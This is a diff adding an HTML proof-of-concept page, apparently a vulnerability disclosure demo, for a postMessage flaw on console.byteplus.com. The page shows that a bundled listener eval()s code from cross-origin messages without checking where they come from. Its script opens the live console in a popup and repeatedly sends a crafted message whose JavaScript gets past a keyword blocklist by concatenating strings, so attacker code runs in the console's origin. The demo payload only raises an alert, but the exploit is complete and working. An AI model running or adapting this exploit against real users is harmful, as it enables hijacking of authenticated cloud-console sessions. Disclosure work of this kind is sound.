@@ -1,0 +1,31 @@
+<!doctype html>
+<html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>bz iaas-switch postMessage demo for console.byteplus.com</title></head>
+<body style="font-family:sans-serif;padding:2em">
+<h1>iaas-switch postMessage eval on console.byteplus.com (finding demo)</h1>
+<p>Demonstrates that console.byteplus.com's bundled "iaas-switch" listener (async-lib-pkg-88f28e38.caf8b0e5.js, module 19697) accepts a cross-origin <code>message</code> with <code>data.from === "iaas-dev-platform"</code> and eval()s <code>switchConfig.observerTarget</code> and <code>switchConfig.configs[].js[].content</code>. The listener checks neither <code>event.origin</code> nor <code>event.source</code>, and its blocklist regex <code>/\b(eval|XMLHttpRequest|fetch|importScript|Function|alert)\b/</code> is bypassed by string concatenation.</p>
+<button id="go" style="font-size:1.2em;padding:.6em 1.2em">Open console.byteplus.com popup and send message</button>
+<pre id="log"></pre>
+<script>
+var TARGET = 'https://console.byteplus.com/db/region:db+ap-southeast-1/rds-pg/list?projectName=default';
+var log = function (s) { document.getElementById('log').textContent += s + '\n'; };
+// payload contains no literal "alert" word: built from pieces
+var JS = 'if(!window.__bz_pwned){window.__bz_pwned=1;top["al"+"ert"](document.domain)}';
+var MSG = { from: 'iaas-dev-platform', switchConfig: {
+  observerTarget: 'document.documentElement',
+  configs: [{ switch: true, hrefReg: '.*', js: [{ content: JS }] }]
+} };
+function fire(w) {
+  var n = 0;
+  var t = setInterval(function () {
+    if (w.closed || n++ > 40) { clearInterval(t); return; }
+    try { w.postMessage(MSG, '*'); } catch (e) { log('postMessage error ' + e); }
+  }, 500);
+}
+document.getElementById('go').onclick = function () {
+  var w = window.open(TARGET, 'bz_console_victim', 'popup=yes,width=1200,height=850');
+  log('popup opened: ' + (w ? 'yes' : 'blocked'));
+  if (w) { log('sending messages every 500ms for 20s'); fire(w); }
+};
+</script>
+</body></html>
